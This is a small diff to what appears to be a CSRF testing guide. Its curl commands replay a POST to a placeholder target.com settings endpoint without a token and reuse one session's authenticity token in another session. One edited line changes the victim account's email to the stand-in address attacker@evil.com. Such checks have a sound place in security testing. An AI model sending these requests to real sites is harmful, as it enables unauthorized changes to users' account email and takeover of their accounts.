@@ -177,7 +177,7 @@ fetch('/api/heartbeat', {method: 'POST', body: JSON.stringify(data)})
 # Capture a valid request, then replay without token
 curl -s -X POST https://target.com/settings/email \
   -H "Cookie: session=YOUR_SESSION" \
-  -d "email=<EMAIL-REDACTED>" \
+  -d "email=attacker@evil.com" \
   -v 2>&1 | grep -E "HTTP|location|error"
 ```
 
@@ -190,7 +190,7 @@ TOKEN_A=$(curl -s https://target.com/settings -H "Cookie: session=SESSION_A" \
 # Use token A in session B's request
 curl -s -X POST https://target.com/settings/update \
   -H "Cookie: session=SESSION_B" \
-  -d "authenticity_token=$TOKEN_A&email=<EMAIL-REDACTED>" \
+  -d "authenticity_token=$TOKEN_A&email=test@test.com" \
   -v
 ```
 
